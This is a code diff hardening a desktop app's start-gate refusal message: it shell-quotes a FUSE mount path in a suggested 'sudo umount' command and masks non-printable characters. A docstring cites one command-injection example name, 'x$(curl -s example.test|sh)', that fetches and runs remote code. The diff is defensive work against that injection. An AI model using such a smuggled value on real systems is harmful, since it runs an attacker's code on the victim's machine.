@@ -69,6 +69,7 @@ import ntpath
 import os
 import re
 import secrets
+import shlex
 import shutil
 import stat
 import sys
@@ -1697,11 +1698,13 @@ class StartRefused(SystemExit):
 
 #: The start gate's refusal when another account's FUSE mount, whose top is
 #: ``top``, sits at, above or inside the data folder ``folder``
-#: (StartGate.refuse). The desktop app's start gate refuses with the same
-#: words (cowork's ``startGateMessage``).
+#: (StartGate.refuse). ``umount_top`` is ``top`` as one word for a POSIX
+#: shell, as ``shlex.quote`` writes it. The desktop app's start gate refuses
+#: with the same words (cowork's ``startGateMessage``).
 _START_REFUSED_ON_OTHERS_FUSE = (
     "Cowork won't start, because another account's FUSE mount at {top} sits at, above or inside {folder}, which "
-    "Cowork keeps private to you. Unmount it (sudo umount {top}), or ask an administrator to, then start Cowork again"
+    "Cowork keeps private to you. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start "
+    "Cowork again"
 )
 
 #: The start gate's refusal when it can't read the mount table (read_the_start_gate).
@@ -1741,21 +1744,44 @@ class StartGate(NamedTuple):
     tops: frozenset[str]
 
     def refuse(self, folders: Iterable[Path]) -> None:
-        """Raise StartRefused when one of the FUSE mounts another account made sits at, above or inside one of ``folders``, naming its top, or when a folder's path can't be followed far enough to tell."""
+        """Raise StartRefused when one of the FUSE mounts another account made sits at, above or inside one of ``folders``, naming its top, or when a folder's path can't be followed far enough to tell.
+
+        Another account names a mount it makes inside a data folder, so the
+        refusal shows each path in one line (_shown_in_one_line), and quotes
+        the top in the command it gives as ``shlex.quote`` does, so a name
+        such as ``x$(curl -s example.test|sh)`` is one word to the shell and
+        never runs when the user pastes the command.
+        """
         for folder in folders:
+            shown_folder = _shown_in_one_line(shown_from_home(folder))
             try:
                 reach = _resolve_beside_others_fuse(folder, self.tops)
             except OSError as exc:
                 raise StartRefused(
-                    _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown_from_home(folder)),
+                    _START_REFUSED_FOLDER_UNRESOLVED.format(folder=shown_folder),
                     reason=UsersFile.MOUNT_UNCHECKED.value,
                 ) from exc
             top = reach.top or _top_at_above_or_inside(reach.real, self.tops)
             if top is not None:
+                shown_top = _shown_in_one_line(top)
                 raise StartRefused(
-                    _START_REFUSED_ON_OTHERS_FUSE.format(top=top, folder=shown_from_home(folder)),
+                    _START_REFUSED_ON_OTHERS_FUSE.format(
+                        top=shown_top, umount_top=shlex.quote(shown_top), folder=shown_folder
+                    ),
                     reason=UsersFile.OTHERS_FUSE.value,
                 )
+
+
+def _shown_in_one_line(path: str) -> str:
+    """``path`` with each character that isn't printable, such as a newline, a tab or another control character, shown as ``?``.
+
+    The start gate's refusal is the one line the desktop shows, and the
+    top of a mount inside a data folder is a name another account chose,
+    which Linux's mount table may hold with a newline in it
+    (_unescaped_mount_path). Printable is ``str.isprintable``: anything
+    but Unicode's "Other" and "Separator" characters, the space excepted.
+    """
+    return "".join(character if character.isprintable() else "?" for character in path)
 
 
 def read_the_start_gate() -> StartGate | None:
